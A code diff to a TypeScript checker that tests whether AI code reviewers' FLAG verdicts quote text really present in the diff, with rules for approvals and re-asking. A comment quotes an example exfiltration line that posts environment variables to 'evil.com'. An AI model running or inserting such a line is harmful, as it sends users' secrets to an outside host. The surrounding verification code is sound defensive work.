@@ -1,18 +1,22 @@
 // Is a review FLAG quoting code that is actually in the diff? Ported from the previous updater's
 // review-ground.ts. ground() returns one word:
-//   GROUNDED    ≥1 quoted snippet from a FLAG line appears in the chunk
+//   GROUNDED    ≥1 quoted snippet appears in the chunk
 //   UNGROUNDED  ≥1 snippet extracted, none of them appear in the chunk
 //   NOQUOTE     no usable snippet (no quotes, or all < MIN_SNIPPET chars)
+// Snippets are double-quoted or backticked text on the first line with the word FLAG or FLAGGED
+// and on every line after it. An answer that opens with APPROVE is read more narrowly: it is
+// GROUNDED by a double-quoted snippet on a line containing FLAG, and otherwise NOQUOTE.
 //
 // Why: reviewers have FLAGged a HEAD range quoting code that is not in it
 // (`requests.post('http://evil.com/log', json=env_vars)`), while another run APPROVEd the
-// identical range. The prompt demands verbatim quotes; this checks them. It never APPROVEs
-// anything by itself: an UNGROUNDED FLAG only earns the chunk one re-review.
+// identical range. The prompt demands verbatim quotes; this checks them. It can change a
+// verdict: in the host apply, NOQUOTE on an answer that may be asked again (mayAskAgain) earns
+// a second ask, and that answer is read in its place. Any other answer is final whatever this
+// says; UNGROUNDED only adds to its reason.
 
 export const MIN_SNIPPET = 8;
 
-// Loosening a match is always the safe direction here: GROUNDED keeps the FLAG
-// standing, UNGROUNDED buys the chunk a second model draw. So both sides are
+// A quote that differs from the diff only in how it was typed still counts. So both sides are
 // folded the same way (review I1, 2026-09-28):
 //   • NFKC — fullwidth / compatibility forms (`ｅｖａｌ`) fold to ASCII;
 //   • strip \p{Cf} — zero-width chars planted in the diff (U+200B) vanish;
@@ -57,27 +61,63 @@ function variants(raw: string): string[] {
   return [...new Set([raw, unesc('nt"\\'), unesc('"\\')])];
 }
 
-// Every quoted snippet on a FLAG line → the list of its candidate pieces: each
-// unescape variant split on elisions (... / …), keeping pieces ≥ MIN_SNIPPET
-// once normalised. A snippet with no such piece is dropped.
+const DOUBLE_QUOTED = /"((?:[^"\\]|\\.)*)"/g;
+
+// One quoted snippet → its candidate pieces: each unescape variant split on elisions
+// (... / …), keeping pieces ≥ MIN_SNIPPET once normalised.
+const candidates = (raw: string): string[] =>
+  variants(raw)
+    .flatMap(v => v.split(/\.\.\.|…/))
+    .map(normalise)
+    .filter(p => p.length >= MIN_SNIPPET);
+
+// The double-quoted snippets on the lines containing FLAG, the only evidence read in an answer that opens with APPROVE.
+const flagLineSnippets = (review: string): string[][] =>
+  review
+    .split("\n")
+    .filter((l) => l.includes("FLAG"))
+    .flatMap((l) => [...l.matchAll(DOUBLE_QUOTED)].map((m) => candidates(m[1] ?? "")))
+    .filter((pieces) => pieces.length > 0);
+
+// Every quoted snippet from the first line with the word FLAG or FLAGGED on → the list of its
+// candidate pieces. A snippet with no piece is dropped.
 export function snippets(review: string): string[][] {
   const out: string[][] = [];
-  for (const line of review.split("\n")) {
-    if (!line.includes("FLAG")) continue;
-    for (const m of line.matchAll(/"((?:[^"\\]|\\.)*)"/g)) {
-      const pieces = variants(m[1] ?? "")
-        .flatMap(v => v.split(/\.\.\.|…/))
-        .map(normalise)
-        .filter(p => p.length >= MIN_SNIPPET);
+  const lines = review.split("\n");
+  const from = lines.findIndex((l) => /\bFLAG(?:GED)?\b/.test(l));
+  for (const line of from < 0 ? [] : lines.slice(from)) {
+    // Two passes, so a stray double quote in the prose cannot swallow a backticked quote.
+    for (const m of [...line.matchAll(DOUBLE_QUOTED), ...line.matchAll(/`([^`]+)`/g)]) {
+      const pieces = candidates(m[1] ?? "");
       if (pieces.length) out.push(pieces);
     }
   }
   return out;
 }
 
+// An answer as a reader sees it: compatibility forms and look-alike letters folded, invisible
+// characters and markdown emphasis gone.
+const readable = (text: string): string => foldConfusables(text.normalize("NFKC")).replace(/\p{Cf}/gu, "").replace(/[*_`]/g, "");
+
+/** Whether the first non-blank line starts with APPROVE, past any markdown, punctuation, list number, "Line 1:" or "Verdict:". */
+function opensWithApprove(text: string): boolean {
+  const line = readable(text).split(/\r\n?|\n/).find((l) => l.trim() !== "") ?? "";
+  return /^approve/i.test(line.replace(/^(?:[^\p{L}\p{N}]+|\d+[.)]|line\s*\d+\s*:|verdict\s*:)+/iu, ""));
+}
+
+/**
+ * The only answers a review may ask a second time: one that opens with APPROVE (a misformatted or contradictory approval,
+ * whatever it says about flags), or one with no "flag" anywhere in any case, an empty one included.
+ */
+export function mayAskAgain(text: string): boolean {
+  return opensWithApprove(text) || !/flag/i.test(readable(text));
+}
+
 export function ground(review: string, chunk: string): "GROUNDED" | "UNGROUNDED" | "NOQUOTE" {
-  const found = snippets(review);
+  const approval = opensWithApprove(review);
+  const found = approval ? flagLineSnippets(review) : snippets(review);
   if (found.length === 0) return "NOQUOTE";
   const hay = normalise(chunk);
-  return found.some(pieces => pieces.some(p => hay.includes(p))) ? "GROUNDED" : "UNGROUNDED";
+  if (found.some(pieces => pieces.some(p => hay.includes(p)))) return "GROUNDED";
+  return approval ? "NOQUOTE" : "UNGROUNDED";
 }
